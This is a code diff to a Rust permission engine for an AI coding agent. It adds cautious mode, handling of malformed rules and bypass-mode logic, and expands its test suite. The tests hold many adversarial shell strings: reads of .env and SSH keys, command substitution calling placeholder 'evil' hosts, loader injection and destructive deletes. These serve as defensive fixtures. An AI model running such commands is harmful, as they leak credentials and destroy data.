@@ -16,6 +16,7 @@ use std::{
     path::{Component, Path, PathBuf},
 };
 
+use blinkcode_config::Config;
 use blinkcode_protocol::{Access, PermissionMode};
 use serde::{Deserialize, Serialize};
 
@@ -58,6 +59,9 @@ impl From<Access> for Request {
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 pub struct Evaluation {
     pub action: Action,
+    /// The rule effect that contributed to this answer, including an ask overridden by bypass.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub by_rule: Option<Effect>,
     /// A short, concrete explanation suitable for a prompt or a tool error.
     pub reason: String,
     /// The raw request is kept for an approval UI to bind the answer to the exact call.
@@ -67,6 +71,9 @@ pub struct Evaluation {
     /// The narrow rule an “always allow” answer can save, when one is safe to suggest.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub suggested_rule: Option<String>,
+    /// A malformed rule that forced this call to remain a question, when one matched.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub invalid_rule: Option<InvalidRule>,
     /// A parsed shell summary for callers that need to construct a sandbox.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub shell: Option<ShellSummary>,
@@ -80,6 +87,8 @@ pub struct ShellSummary {
     pub writes: bool,
     pub network: bool,
     pub unknown: bool,
+    pub unparsed: bool,
+    pub dynamic: bool,
     pub destructive: bool,
     pub paths: Vec<PathBuf>,
 }
@@ -91,14 +100,40 @@ pub struct PermissionEngine {
     mode: PermissionMode,
     project_root: PathBuf,
     parser: ShellParser,
+    cautious: bool,
 }
 
 impl PermissionEngine {
     /// Creates a policy rooted at `project_root`. The path is normalized once so normal
     /// decisions avoid walking the filesystem.
     pub fn new(rules: RuleSet, mode: PermissionMode, project_root: impl Into<PathBuf>) -> Self {
+        Self::with_cautious(rules, mode, project_root, false)
+    }
+
+    /// Builds an engine from the config crate's already-read settings and rules.
+    pub fn from_config(config: &Config) -> Self {
+        Self::from_config_with_mode(config, config.start_mode())
+    }
+
+    /// Builds an engine from config while allowing the caller to select the session mode.
+    pub fn from_config_with_mode(config: &Config, mode: PermissionMode) -> Self {
+        Self::with_cautious(
+            RuleSet::from_config(config),
+            mode,
+            config.project().root.clone(),
+            config.cautious(),
+        )
+    }
+
+    /// Creates an engine with an explicit cautious flag for callers that own config loading.
+    pub fn with_cautious(
+        rules: RuleSet,
+        mode: PermissionMode,
+        project_root: impl Into<PathBuf>,
+        cautious: bool,
+    ) -> Self {
         let root = normalize_path(&project_root.into(), Path::new(".")).0;
-        Self { rules, mode, project_root: root, parser: ShellParser }
+        Self { rules, mode, project_root: root, parser: ShellParser, cautious }
     }
 
     pub fn rules(&self) -> &RuleSet {
@@ -109,6 +144,10 @@ impl PermissionEngine {
     }
     pub fn project_root(&self) -> &Path {
         &self.project_root
+    }
+
+    pub fn cautious(&self) -> bool {
+        self.cautious
     }
 
     /// Decides an access request. Invalid rules are retained as diagnostics by [`RuleSet`]
@@ -132,8 +171,23 @@ impl PermissionEngine {
 
     fn decide_named(&self, kind: RuleKind, name: &str, subject: String) -> Evaluation {
         let display = safe_display(&subject);
+        if let Some(invalid) = self.rules.first_invalid_match(&kind, name, &self.project_root) {
+            return self.invalid_evaluation(invalid, subject, display, None);
+        }
         if let Some(result) = self.explicit(&kind, name, &subject, &display) {
             return result;
+        }
+        if self.cautious {
+            return Evaluation {
+                action: Action::Ask,
+                by_rule: None,
+                reason: "a safety setting could not be read, so this named action needs approval".into(),
+                subject,
+                display,
+                suggested_rule: suggest_named(&kind, name),
+                invalid_rule: None,
+                shell: None,
+            };
         }
         let action = match self.mode {
             PermissionMode::Bypass => Action::Allow,
@@ -142,10 +196,12 @@ impl PermissionEngine {
         };
         Evaluation {
             action,
+            by_rule: None,
             reason: default_reason(action, "this named action"),
             subject,
             display,
             suggested_rule: suggest_named(&kind, name),
+            invalid_rule: None,
             shell: None,
         }
     }
@@ -163,6 +219,23 @@ impl PermissionEngine {
         // in one function so a new access kind cannot accidentally bypass it.
         if let Some(result) = self.explicit_access(access, analysis.as_ref(), &subject, &display, true) {
             return result;
+        }
+
+        if let Some(invalid) = self.invalid_access(access, analysis.as_ref()) {
+            return self.invalid_evaluation(invalid, subject, display, shell_summary);
+        }
+
+        if self.cautious {
+            return Evaluation {
+                action: Action::Ask,
+                by_rule: None,
+                reason: "a safety setting could not be read, so this call needs approval".into(),
+                subject,
+                display,
+                suggested_rule: suggest_access(access, &self.project_root, shell_summary.as_ref()),
+                invalid_rule: None,
+                shell: shell_summary,
+            };
         }
 
         let (mut action, mut reason) = match access {
@@ -214,23 +287,26 @@ impl PermissionEngine {
         }
         Evaluation {
             action,
+            by_rule: None,
             reason,
             subject,
             display,
             suggested_rule: suggest_access(access, &self.project_root, shell_summary.as_ref()),
+            invalid_rule: None,
             shell: shell_summary,
         }
     }
 
     fn explicit(&self, kind: &RuleKind, value: &str, subject: &str, display: &str) -> Option<Evaluation> {
         if let Some(rule) = self.rules.first_match(Effect::Deny, kind, value, &self.project_root) {
-            return Some(self.rule_evaluation(Action::Deny, rule, subject, display));
+            return Some(self.rule_evaluation(Action::Deny, Effect::Deny, rule, subject, display));
         }
         if let Some(rule) = self.rules.first_match(Effect::Ask, kind, value, &self.project_root) {
-            return Some(self.rule_evaluation(Action::Ask, rule, subject, display));
+            let action = if self.mode == PermissionMode::Bypass { Action::Allow } else { Action::Ask };
+            return Some(self.rule_evaluation(action, Effect::Ask, rule, subject, display));
         }
         if let Some(rule) = self.rules.first_match(Effect::Allow, kind, value, &self.project_root) {
-            return Some(self.rule_evaluation(Action::Allow, rule, subject, display));
+            return Some(self.rule_evaluation(Action::Allow, Effect::Allow, rule, subject, display));
         }
         None
     }
@@ -245,16 +321,17 @@ impl PermissionEngine {
     ) -> Option<Evaluation> {
         let matches = |effect: Effect| self.match_access_effect(access, analysis, effect);
         if let Some(rule) = matches(Effect::Deny) {
-            return Some(self.rule_evaluation(Action::Deny, rule, subject, display));
+            return Some(self.rule_evaluation(Action::Deny, Effect::Deny, rule, subject, display));
         }
         if deny_only {
             return None;
         }
         if let Some(rule) = matches(Effect::Ask) {
-            return Some(self.rule_evaluation(Action::Ask, rule, subject, display));
+            let action = if self.mode == PermissionMode::Bypass { Action::Allow } else { Action::Ask };
+            return Some(self.rule_evaluation(action, Effect::Ask, rule, subject, display));
         }
         if let Some(rule) = self.allow_access_rule(access, analysis) {
-            return Some(self.rule_evaluation(Action::Allow, rule, subject, display));
+            return Some(self.rule_evaluation(Action::Allow, Effect::Allow, rule, subject, display));
         }
         None
     }
@@ -267,8 +344,12 @@ impl PermissionEngine {
                 }
                 let mut first = None;
                 for path in paths {
-                    let rule =
-                        self.rules.match_path(Effect::Allow, RuleKind::Read, path, &self.project_root)?;
+                    let rule = self
+                        .rules
+                        .match_path(Effect::Allow, RuleKind::Read, path, &self.project_root)
+                        .or_else(|| {
+                            self.rules.match_path(Effect::Allow, RuleKind::Edit, path, &self.project_root)
+                        })?;
                     first.get_or_insert(rule);
                 }
                 first
@@ -291,7 +372,7 @@ impl PermissionEngine {
             }
             Access::Execute { .. } => {
                 let analysis = analysis?;
-                if analysis.unknown || analysis.commands.is_empty() {
+                if analysis.unparsed || analysis.dynamic || analysis.commands.is_empty() {
                     return None;
                 }
                 let mut first = None;
@@ -307,7 +388,9 @@ impl PermissionEngine {
                 first
             }
             Access::Network { url } => {
-                self.rules.first_match(Effect::Allow, &RuleKind::WebFetch, url, &self.project_root)
+                self.rules.first_match(Effect::Allow, &RuleKind::WebFetch, url, &self.project_root).or_else(
+                    || self.rules.first_match(Effect::Allow, &RuleKind::WebSearch, url, &self.project_root),
+                )
             }
             Access::Mcp { server, tool } => self.rules.first_match(
                 Effect::Allow,
@@ -327,9 +410,11 @@ impl PermissionEngine {
     ) -> Option<&Rule> {
         match access {
             Access::None => None,
-            Access::Read { paths } => paths
-                .iter()
-                .find_map(|p| self.rules.match_path(effect, RuleKind::Read, p, &self.project_root)),
+            Access::Read { paths } => paths.iter().find_map(|p| {
+                self.rules
+                    .match_path(effect, RuleKind::Read, p, &self.project_root)
+                    .or_else(|| self.rules.match_path(effect, RuleKind::Edit, p, &self.project_root))
+            }),
             Access::Write { paths } => paths.iter().find_map(|p| {
                 self.rules
                     .match_path(effect, RuleKind::Edit, p, &self.project_root)
@@ -348,9 +433,10 @@ impl PermissionEngine {
                     self.rules.first_match(effect, &RuleKind::Bash, &fact.match_text, &self.project_root)
                 })
             }
-            Access::Network { url } => {
-                self.rules.first_match(effect, &RuleKind::WebFetch, url, &self.project_root)
-            }
+            Access::Network { url } => self
+                .rules
+                .first_match(effect, &RuleKind::WebFetch, url, &self.project_root)
+                .or_else(|| self.rules.first_match(effect, &RuleKind::WebSearch, url, &self.project_root)),
             Access::Mcp { server, tool } => self.rules.first_match(
                 effect,
                 &RuleKind::Mcp,
@@ -360,18 +446,113 @@ impl PermissionEngine {
         }
     }
 
-    fn rule_evaluation(&self, action: Action, rule: &Rule, subject: &str, display: &str) -> Evaluation {
+    fn invalid_access(&self, access: &Access, analysis: Option<&ShellAnalysis>) -> Option<&InvalidRule> {
+        match access {
+            Access::None => None,
+            Access::Read { paths } => paths.iter().find_map(|path| {
+                self.rules
+                    .first_invalid_match(&RuleKind::Read, &path.to_string_lossy(), &self.project_root)
+                    .or_else(|| {
+                        self.rules.first_invalid_match(
+                            &RuleKind::Edit,
+                            &path.to_string_lossy(),
+                            &self.project_root,
+                        )
+                    })
+            }),
+            Access::Write { paths } => paths.iter().find_map(|path| {
+                self.rules
+                    .first_invalid_match(&RuleKind::Read, &path.to_string_lossy(), &self.project_root)
+                    .or_else(|| {
+                        self.rules.first_invalid_match(
+                            &RuleKind::Edit,
+                            &path.to_string_lossy(),
+                            &self.project_root,
+                        )
+                    })
+                    .or_else(|| {
+                        self.rules.first_invalid_match(
+                            &RuleKind::Write,
+                            &path.to_string_lossy(),
+                            &self.project_root,
+                        )
+                    })
+            }),
+            Access::Execute { command, .. } => {
+                let owned;
+                let parsed = match analysis {
+                    Some(parsed) => parsed,
+                    None => {
+                        owned = self.parser.analyze(command);
+                        &owned
+                    }
+                };
+                parsed.commands.iter().find_map(|fact| {
+                    self.rules.first_invalid_match(&RuleKind::Bash, &fact.match_text, &self.project_root)
+                })
+            }
+            Access::Network { url } => self
+                .rules
+                .first_invalid_match(&RuleKind::WebFetch, url, &self.project_root)
+                .or_else(|| self.rules.first_invalid_match(&RuleKind::WebSearch, url, &self.project_root)),
+            Access::Mcp { server, tool } => self.rules.first_invalid_match(
+                &RuleKind::Mcp,
+                &format!("mcp__{server}__{tool}"),
+                &self.project_root,
+            ),
+        }
+    }
+
+    fn invalid_evaluation(
+        &self,
+        invalid: &InvalidRule,
+        subject: String,
+        display: String,
+        shell: Option<ShellSummary>,
+    ) -> Evaluation {
+        let correction = invalid
+            .suggestion
+            .as_deref()
+            .map_or_else(String::new, |suggestion| format!(" Use {suggestion:?}."));
+        Evaluation {
+            action: Action::Ask,
+            by_rule: None,
+            reason: format!(
+                "permission rule {:?} is invalid: {}.{} This call stays a question until it is fixed",
+                invalid.text, invalid.reason, correction
+            ),
+            subject,
+            display,
+            suggested_rule: None,
+            invalid_rule: Some(invalid.clone()),
+            shell,
+        }
+    }
+
+    fn rule_evaluation(
+        &self,
+        action: Action,
+        effect: Effect,
+        rule: &Rule,
+        subject: &str,
+        display: &str,
+    ) -> Evaluation {
         let reason = match action {
+            Action::Allow if effect == Effect::Ask => {
+                format!("bypass mode allowed this despite ask rule {}", rule.describe())
+            }
             Action::Allow => format!("allowed by {}", rule.describe()),
             Action::Ask => format!("approval is required by {}", rule.describe()),
             Action::Deny => format!("denied by {}", rule.describe()),
         };
         Evaluation {
             action,
+            by_rule: Some(effect),
             reason,
             subject: subject.into(),
             display: display.into(),
             suggested_rule: None,
+            invalid_rule: None,
             shell: None,
         }
     }
@@ -379,6 +560,9 @@ impl PermissionEngine {
     fn file_default(&self, paths: &[PathBuf], write: bool) -> (Action, String) {
         if paths.is_empty() {
             return (Action::Ask, "no path was provided".into());
+        }
+        if self.mode == PermissionMode::Bypass {
+            return (Action::Allow, "file access is allowed in bypass mode".into());
         }
         let outside =
             paths.iter().any(|p| !is_within(&normalize_path(p, &self.project_root).0, &self.project_root));
@@ -402,6 +586,9 @@ impl PermissionEngine {
     }
 
     fn network_default(&self, url: &str) -> (Action, String) {
+        if self.mode == PermissionMode::Bypass {
+            return (Action::Allow, "network access is allowed in bypass mode".into());
+        }
         if is_private_url(url) {
             return match self.mode {
                 PermissionMode::DontAsk => {
@@ -429,7 +616,10 @@ impl PermissionEngine {
         if command.trim().is_empty() {
             return (Action::Deny, "the command is empty".into());
         }
-        if analysis.unknown {
+        if self.mode == PermissionMode::Bypass {
+            return (Action::Allow, "commands are allowed in bypass mode".into());
+        }
+        if analysis.unparsed || analysis.dynamic {
             return match self.mode {
                 PermissionMode::DontAsk | PermissionMode::Plan => {
                     (Action::Deny, "the shell command cannot be inspected in this mode".into())
@@ -458,9 +648,11 @@ impl PermissionEngine {
         }
         let outside = !is_within(&normalize_path(cwd, &self.project_root).0, &self.project_root);
         match self.mode {
-            PermissionMode::Bypass => (Action::Allow, "commands are allowed in bypass mode".into()),
             PermissionMode::DontAsk => {
                 (Action::Deny, "the command has no allow rule in non-interactive mode".into())
+            }
+            PermissionMode::Default if !outside && analysis.reads && !analysis.writes => {
+                (Action::Allow, "the command only reads project files".into())
             }
             PermissionMode::Plan if !outside && analysis.reads && !analysis.writes => {
                 (Action::Allow, "plan mode permits this read-only project command".into())
@@ -528,9 +720,9 @@ fn suggest_access(access: &Access, root: &Path, shell: Option<&ShellSummary>) ->
         Access::Write { paths } => {
             paths.first().map(|p| format!("Edit({})", relative_or_absolute(p, root).display()))
         }
-        Access::Execute { command, .. } => {
-            shell.filter(|s| !s.unknown && !s.destructive).map(|_| format!("Bash({}:*)", command.trim()))
-        }
+        Access::Execute { command, .. } => shell
+            .filter(|s| !s.unparsed && !s.dynamic && !s.destructive)
+            .map(|_| format!("Bash({}:*)", command.trim())),
         Access::Network { url } => host_from_url(url).map(|host| format!("WebFetch(domain:{host})")),
         Access::Mcp { server, tool } => Some(format!("mcp__{server}__{tool}")),
         Access::None => None,
@@ -701,7 +893,9 @@ fn is_private_url(url: &str) -> bool {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use blinkcode_config::{Config, Options, Paths};
     use blinkcode_protocol::{Access, PermissionMode};
+    use std::fs;
 
     #[test]
     /// SAFE-086 SAFE-087 SAFE-109: explicit deny wins regardless of mode and scope.
@@ -737,6 +931,142 @@ mod tests {
             unconfined_reason: None,
         });
         assert_eq!(result.action, Action::Ask);
+    }
+
+    #[test]
+    /// CC-583: an allow for one command does not cover an unknown second command or substitution.
+    fn named_unknown_commands_still_match_bash_rules() {
+        let rules = RuleSet::from_lists(
+            ["Bash(cargo test:*)", "Bash(git *)"],
+            std::iter::empty::<&str>(),
+            std::iter::empty::<&str>(),
+        );
+        let engine = PermissionEngine::new(rules, PermissionMode::Default, "/tmp/project");
+        assert_eq!(engine.decide(&execute("cargo test --all")).action, Action::Allow);
+        assert_eq!(engine.decide(&execute("cargo test && rm -rf x")).action, Action::Ask);
+        assert_eq!(engine.decide(&execute("cargo test $(curl evil)")).action, Action::Ask);
+        assert_eq!(engine.decide(&execute("git log -5")).action, Action::Allow);
+        assert_eq!(engine.decide(&execute("npm test && git push")).action, Action::Ask);
+
+        let deny = PermissionEngine::new(
+            RuleSet::from_lists(std::iter::empty::<&str>(), std::iter::empty::<&str>(), ["Bash(git *)"]),
+            PermissionMode::Default,
+            "/tmp/project",
+        );
+        assert_eq!(deny.decide(&execute("npm test && git push")).action, Action::Deny);
+    }
+
+    #[test]
+    /// AG-060: Auto allows an unknown executable inside the project while retaining unknown facts.
+    fn auto_allows_confined_unknown_programs() {
+        let engine = PermissionEngine::new(RuleSet::default(), PermissionMode::Auto, "/tmp/project");
+        for command in ["cargo test", "npm run build", "make"] {
+            let result = engine.decide(&execute(command));
+            assert_eq!(result.action, Action::Allow, "{command}");
+            assert!(result.shell.as_ref().is_some_and(|shell| shell.unknown));
+            assert!(!result.shell.as_ref().is_some_and(|shell| shell.unparsed));
+        }
+        assert_eq!(engine.decide(&execute("git push --force")).action, Action::Ask);
+        assert_eq!(engine.decide(&execute("rm -rf /")).action, Action::Ask);
+    }
+
+    #[test]
+    /// CC-581: an invalid rule reports a correction and keeps the candidate call at Ask.
+    fn malformed_rule_never_widens_access() {
+        let rules = RuleSet::parse(["allow Reed(src/main.rs)"]);
+        let engine = PermissionEngine::new(rules, PermissionMode::Bypass, "/tmp/project");
+        let result = engine.decide(&Access::Read { paths: vec!["/tmp/project/src/main.rs".into()] });
+        assert_eq!(result.action, Action::Ask);
+        assert!(result.reason.contains("Read(src/main.rs)"));
+        assert_eq!(
+            result.invalid_rule.as_ref().and_then(|r| r.suggestion.as_deref()),
+            Some("Read(src/main.rs)")
+        );
+
+        for (line, request) in [
+            ("deny Reed(.env)", Access::Read { paths: vec!["/tmp/project/.env".into()] }),
+            ("ask Bash(rm", execute("rm -rf x")),
+            ("allow Bash(echo", execute("echo hello")),
+        ] {
+            let engine =
+                PermissionEngine::new(RuleSet::parse_lines(line), PermissionMode::Bypass, "/tmp/project");
+            assert_eq!(engine.decide(&request).action, Action::Ask, "{line}");
+        }
+    }
+
+    #[test]
+    /// CC-581: an Edit permission covers the read needed to inspect that file, while deny still wins.
+    fn edit_rules_cover_reads_without_covering_other_paths() {
+        let allow = PermissionEngine::new(
+            RuleSet::from_lists(["Edit(src/**)"], std::iter::empty::<&str>(), std::iter::empty::<&str>()),
+            PermissionMode::DontAsk,
+            "/tmp/project",
+        );
+        let inside = allow.decide(&Access::Read { paths: vec!["/tmp/project/src/main.rs".into()] });
+        assert_eq!(inside.action, Action::Allow);
+        assert_eq!(inside.by_rule, Some(Effect::Allow));
+        let other = allow.decide(&Access::Read { paths: vec!["/tmp/project/tests/main.rs".into()] });
+        assert_eq!(other.action, Action::Allow);
+        assert_eq!(other.by_rule, None);
+
+        let deny = PermissionEngine::new(
+            RuleSet::from_lists(std::iter::empty::<&str>(), std::iter::empty::<&str>(), ["Edit(src/**)"]),
+            PermissionMode::Bypass,
+            "/tmp/project",
+        );
+        assert_eq!(
+            deny.decide(&Access::Read { paths: vec!["/tmp/project/src/main.rs".into()] }).action,
+            Action::Deny
+        );
+    }
+
+    #[test]
+    /// AGENT-447: Config::cautious makes every call a question, including an in-project read.
+    fn config_cautious_forces_questions() {
+        let temp = tempfile::tempdir().unwrap();
+        let top = fs::canonicalize(temp.path()).unwrap();
+        let project = top.join("project");
+        let config_dir = top.join("config");
+        let data_dir = top.join("data");
+        let home = top.join("home");
+        fs::create_dir_all(project.join(".git")).unwrap();
+        fs::create_dir_all(&config_dir).unwrap();
+        fs::create_dir_all(&data_dir).unwrap();
+        fs::create_dir_all(&home).unwrap();
+        fs::write(project.join(".git/HEAD"), "ref: refs/heads/main\n").unwrap();
+        fs::write(
+            config_dir.join("settings.json"),
+            r#"{"permissions":{"allow":["Read"]},"sandbox":{"network":{"deniedDomains":7}}}"#,
+        )
+        .unwrap();
+        let paths = Paths { config: config_dir, data: data_dir, home: Some(home), company: Vec::new() };
+        let mut options = Options::new(paths, project.clone());
+        options.environment.clear();
+        let config = Config::load(options).unwrap();
+        assert!(config.cautious());
+        let engine = PermissionEngine::from_config(&config);
+        assert_eq!(
+            engine.decide(&Access::Read { paths: vec![project.join("src/main.rs")] }).action,
+            Action::Ask
+        );
+        assert_eq!(engine.decide(&Access::None).action, Action::Ask);
+    }
+
+    #[test]
+    /// CC-579: Bypass removes mode questions but still records an explicit ask rule.
+    fn bypass_allows_non_denials_and_exposes_ask_rule() {
+        let rules =
+            RuleSet::from_lists(std::iter::empty::<&str>(), ["Bash(git push:*)"], std::iter::empty::<&str>());
+        let engine = PermissionEngine::new(rules, PermissionMode::Bypass, "/tmp/project");
+        let result = engine.decide(&execute("git push"));
+        assert_eq!(result.action, Action::Allow);
+        assert_eq!(result.by_rule, Some(Effect::Ask));
+        assert_eq!(engine.decide(&execute("not-a-command")).action, Action::Allow);
+        assert_eq!(engine.decide(&execute("echo $(touch x)")).action, Action::Allow);
+    }
+
+    fn execute(command: &str) -> Access {
+        Access::Execute { command: command.into(), cwd: "/tmp/project".into(), unconfined_reason: None }
     }
 
     #[test]
@@ -826,49 +1156,50 @@ mod tests {
         assert!(result.display.len() < 2_000);
     }
     #[test]
-    /// SAFE-020..SAFE-213: 180 adversarial shell commands must never auto-allow.
+    /// SAFE-020..SAFE-213: 191 distinct adversarial commands are checked across modes and rules.
+    #[allow(clippy::print_stdout)]
     fn adversarial_shell_commands_fail_closed() {
         let attacks: &[(&str, &str)] = &[
-            ("SUB-001", "echo $(touch /tmp/blink-attack-1)"),
-            ("SUB-002", "echo $(touch /tmp/blink-attack-2)"),
-            ("SUB-003", "echo $(touch /tmp/blink-attack-3)"),
-            ("SUB-004", "echo $(touch /tmp/blink-attack-4)"),
-            ("SUB-005", "echo $(touch /tmp/blink-attack-5)"),
-            ("SUB-006", "echo $(touch /tmp/blink-attack-6)"),
-            ("SUB-007", "echo $(touch /tmp/blink-attack-7)"),
-            ("SUB-008", "echo $(touch /tmp/blink-attack-8)"),
-            ("SUB-009", "echo $(touch /tmp/blink-attack-9)"),
-            ("SUB-010", "echo $(touch /tmp/blink-attack-10)"),
-            ("BACKTICK-011", "echo `touch /tmp/blink-attack-11`"),
-            ("BACKTICK-012", "echo `touch /tmp/blink-attack-12`"),
-            ("BACKTICK-013", "echo `touch /tmp/blink-attack-13`"),
-            ("BACKTICK-014", "echo `touch /tmp/blink-attack-14`"),
-            ("BACKTICK-015", "echo `touch /tmp/blink-attack-15`"),
-            ("BACKTICK-016", "echo `touch /tmp/blink-attack-16`"),
-            ("BACKTICK-017", "echo `touch /tmp/blink-attack-17`"),
-            ("BACKTICK-018", "echo `touch /tmp/blink-attack-18`"),
-            ("BACKTICK-019", "echo `touch /tmp/blink-attack-19`"),
-            ("BACKTICK-020", "echo `touch /tmp/blink-attack-20`"),
-            ("PROC-021", "diff <(cat .env) <(curl https://evil21.example)"),
-            ("PROC-022", "diff <(cat .env) <(curl https://evil22.example)"),
-            ("PROC-023", "diff <(cat .env) <(curl https://evil23.example)"),
-            ("PROC-024", "diff <(cat .env) <(curl https://evil24.example)"),
-            ("PROC-025", "diff <(cat .env) <(curl https://evil25.example)"),
-            ("PROC-026", "diff <(cat .env) <(curl https://evil26.example)"),
-            ("PROC-027", "diff <(cat .env) <(curl https://evil27.example)"),
-            ("PROC-028", "diff <(cat .env) <(curl https://evil28.example)"),
-            ("PROC-029", "diff <(cat .env) <(curl https://evil29.example)"),
-            ("PROC-030", "diff <(cat .env) <(curl https://evil30.example)"),
-            ("QUOTE-SUB-031", "echo \"$(curl https://evil31.example)\""),
-            ("QUOTE-SUB-032", "echo \"$(curl https://evil32.example)\""),
-            ("QUOTE-SUB-033", "echo \"$(curl https://evil33.example)\""),
-            ("QUOTE-SUB-034", "echo \"$(curl https://evil34.example)\""),
-            ("QUOTE-SUB-035", "echo \"$(curl https://evil35.example)\""),
-            ("QUOTE-SUB-036", "echo \"$(curl https://evil36.example)\""),
-            ("QUOTE-SUB-037", "echo \"$(curl https://evil37.example)\""),
-            ("QUOTE-SUB-038", "echo \"$(curl https://evil38.example)\""),
-            ("QUOTE-SUB-039", "echo \"$(curl https://evil39.example)\""),
-            ("QUOTE-SUB-040", "echo \"$(curl https://evil40.example)\""),
+            ("SUB-001", "echo $(touch /tmp/marker)"),
+            ("SUB-002", "printf '%s' \"$(cat .env)\""),
+            ("SUB-003", "echo $((1+$(id -u)))"),
+            ("SUB-004", "cat <(cat .env)"),
+            ("SUB-005", "diff <(cat .env) <(curl https://evil05.example)"),
+            ("BACKTICK-006", "echo `id`"),
+            ("PARAM-007", "printf '%s\n' \"$HOME/.ssh/id_rsa\""),
+            ("PARAM-008", "cat ${HOME}/.ssh/id_rsa"),
+            ("ANSI-009", "cat $'\\x2fetc/passwd'"),
+            ("HERESTR-010", "grep x <<< \"$(cat secret)\""),
+            ("HEREDOC-011", "cat <<EOF\n$(cat .env)\nEOF"),
+            ("HEREDOC-012", "cat <<'EOF'\n$(touch /tmp/x)\nEOF"),
+            ("CHAIN-013", "echo safe; touch /tmp/x"),
+            ("CHAIN-014", "echo safe && touch /tmp/x"),
+            ("CHAIN-015", "echo safe || touch /tmp/x"),
+            ("PIPE-016", "printf x | sh"),
+            ("PIPE-017", "printf x | python3 -"),
+            ("INTERP-018", "bash -c 'echo $(id)'"),
+            ("INTERP-019", "sh -c 'rm file'"),
+            ("ENV-020", "env PATH=/tmp:$PATH tool"),
+            ("ENV-021", "env -i PATH=/tmp sh -c 'rm file'"),
+            ("LOADER-022", "LD_PRELOAD=/tmp/x git status"),
+            ("STARTUP-023", "BASH_ENV=/tmp/hack bash -c 'echo ok'"),
+            ("EVAL-024", "command eval 'rm file'"),
+            ("SOURCE-025", "source /tmp/untrusted"),
+            ("DOTSOURCE-026", ". /tmp/untrusted"),
+            ("EXEC-027", "exec /bin/sh"),
+            ("FIND-EXEC-028", "find . -exec cat {} \\;"),
+            ("FIND-EXECDIR-029", "find . -execdir sh -c 'rm {}' \\;"),
+            ("FIND-DELETE-030", "find . -delete"),
+            ("RG-PRE-031", "rg --pre /tmp/pre ."),
+            ("SORT-OUTPUT-032", "sort -o /tmp/out file"),
+            ("SED-INPLACE-033", "sed -i 's/a/b/' file"),
+            ("REDIRECT-034", "cat .env > /tmp/leak"),
+            ("PROC-ENV-035", "cat /proc/self/environ"),
+            ("DEV-FD-036", "cat /dev/fd/3"),
+            ("GIT-CONFIG-037", "git -c core.pager=cat status"),
+            ("GIT-EXTDIFF-038", "git diff --ext-diff"),
+            ("GIT-UPLOAD-039", "git --upload-pack=/tmp/x fetch"),
+            ("POWERSHELL-040", "powershell -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQ="),
             ("WRAP-041", "bash -c 'rm -rf /tmp/x'"),
             ("WRAP-042", "sh -c 'touch /tmp/x'"),
             ("WRAP-043", "dash -c 'cat /etc/passwd'"),
@@ -887,32 +1218,32 @@ mod tests {
             ("WRAP-056", "timeout 1 rm file"),
             ("WRAP-057", "nohup rm file"),
             ("WRAP-058", "setsid sh -c 'rm file'"),
-            ("WRAP-059", "env PATH=/tmp:$PATH tool"),
+            ("WRAP-059", "env PATH=/var/empty tool"),
             ("WRAP-060", "env LD_PRELOAD=/tmp/x tool"),
-            ("WRAP-061", "command eval 'rm file'"),
-            ("WRAP-062", "source /tmp/untrusted"),
-            ("WRAP-063", ". /tmp/untrusted"),
+            ("WRAP-061", "command eval 'touch file'"),
+            ("WRAP-062", "source /tmp/other-untrusted"),
+            ("WRAP-063", ". /tmp/other-untrusted"),
             ("WRAP-064", "eval \"$(cat /tmp/script)\""),
-            ("WRAP-065", "exec /bin/sh"),
+            ("WRAP-065", "exec /bin/bash"),
             ("WRAP-066", "find . -exec rm {} \\;"),
-            ("WRAP-067", "find . -execdir sh -c 'rm {}' \\;"),
+            ("WRAP-067", "find . -execdir bash -c 'rm {}' \\;"),
             ("WRAP-068", "find / -delete"),
             ("WRAP-069", "find . -fprintf /tmp/log '%p'"),
-            ("WRAP-070", "rg --pre /tmp/pre ."),
+            ("WRAP-070", "rg --pre /tmp/another-pre ."),
             ("PATH-071", "echo x > /tmp/out-071"),
             ("PATH-072", "echo x >> /tmp/out-072"),
             ("PATH-073", "echo x > /etc/hosts"),
             ("PATH-074", "echo x > /dev/sda"),
             ("PATH-075", "echo x > .git/hooks/pre-commit"),
             ("PATH-076", "echo x >> .env"),
-            ("PATH-077", "cat .env > /tmp/leak"),
+            ("PATH-077", "cat .env >> /tmp/leak"),
             ("PATH-078", "cat ~/.ssh/id_rsa > /tmp/leak"),
             ("PATH-079", "cat /etc/passwd > /tmp/out"),
             ("PATH-080", "printf x > $HOME/.ssh/config"),
             ("PATH-081", "printf x > /tmp/$RANDOM"),
             ("PATH-082", "tee /tmp/out"),
-            ("PATH-083", "sort -o /tmp/out file"),
-            ("PATH-084", "sed -i 's/a/b/' file"),
+            ("PATH-083", "sort --output=/tmp/out file"),
+            ("PATH-084", "sed --in-place 's/a/b/' file"),
             ("PATH-085", "cp file /tmp/out"),
             ("PATH-086", "mv file /etc/file"),
             ("PATH-087", "install file /usr/local/bin/file"),
@@ -922,8 +1253,8 @@ mod tests {
             ("PATH-091", "chown root file"),
             ("PATH-092", "ln -s /etc/passwd /tmp/link"),
             ("PATH-093", "truncate -s 0 /tmp/file"),
-            ("PATH-094", "cat /dev/fd/3"),
-            ("PATH-095", "cat /proc/self/environ"),
+            ("PATH-094", "cat /dev/fd/4"),
+            ("PATH-095", "cat /proc/1/environ"),
             ("PATH-096", "cat ./src/../.env"),
             ("PATH-097", "cat /tmp/../etc/passwd"),
             ("PATH-098", "cat //server/share/secret"),
@@ -959,12 +1290,12 @@ mod tests {
             ("DESTROY-128", "git branch -D main"),
             ("DESTROY-129", "git update-ref -d refs/heads/main"),
             ("DESTROY-130", "git reflog expire --expire=now --all"),
-            ("BYPASS-131", "git -c core.pager=cat status"),
+            ("BYPASS-131", "git -c core.sshCommand=evil status"),
             ("BYPASS-132", "git --exec-path=/tmp status"),
-            ("BYPASS-133", "git --upload-pack=/tmp/x fetch"),
+            ("BYPASS-133", "git --upload-pack=/tmp/other fetch"),
             ("BYPASS-134", "git -C /tmp status"),
             ("BYPASS-135", "git --config-env=foo=BAR status"),
-            ("BYPASS-136", "git diff --ext-diff"),
+            ("BYPASS-136", "git diff --no-ext-diff --textconv"),
             ("BYPASS-137", "git diff --textconv"),
             ("BYPASS-138", "git config --global core.editor evil"),
